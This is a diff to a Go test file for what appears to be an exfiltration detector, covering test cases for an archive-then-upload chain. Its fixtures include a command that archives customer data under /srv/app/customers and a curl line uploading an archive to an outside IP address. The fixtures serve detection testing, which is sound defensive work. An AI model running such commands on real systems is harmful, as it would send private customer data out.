@@ -2,6 +2,7 @@ package detect
 
 import (
 	"fmt"
+	"path"
 	"testing"
 	"time"
 
@@ -53,7 +54,7 @@ func (s stage) apply(b *tb) {
 		b.add(h(3), event.NetConn, event.Event{PID: 50, DstIP: s.baseline, DstPort: 443})
 	}
 	at := h(30)
-	b.add(at, event.Exec, event.Event{PID: 600, Exe: s.archiver, Cmd: "tar czf /tmp/c.tgz /srv/app/customers", UID: "1002"})
+	b.add(at, event.Exec, event.Event{PID: 600, Exe: s.archiver, Cmd: path.Base(s.archiver) + " czf /tmp/c.tgz /srv/app/customers", UID: "1002"})
 	rp := 600
 	if s.readPID != 0 {
 		rp = s.readPID
@@ -97,7 +98,7 @@ func TestArchiveAndUploadNeedsTheWholeChain(t *testing.T) {
 		"too few files":                     {files: 9},
 		"an upload that is too late":        {upload: 31 * time.Minute},
 		"an upload that does not name it":   {cmd: "curl -T /tmp/other.tgz https://203.0.113.80/in"},
-		"a tool that is not an uploader":    {uploader: "/bin/cat"},
+		"a tool that is not an uploader":    {uploader: "/bin/cat", cmd: "cat /tmp/c.tgz"},
 		"an archiver that is not":           {archiver: "/bin/cat"},
 		"a different process connects":      {pid: 777},
 		"to a host we run":                  {dst: "10.0.0.12"},
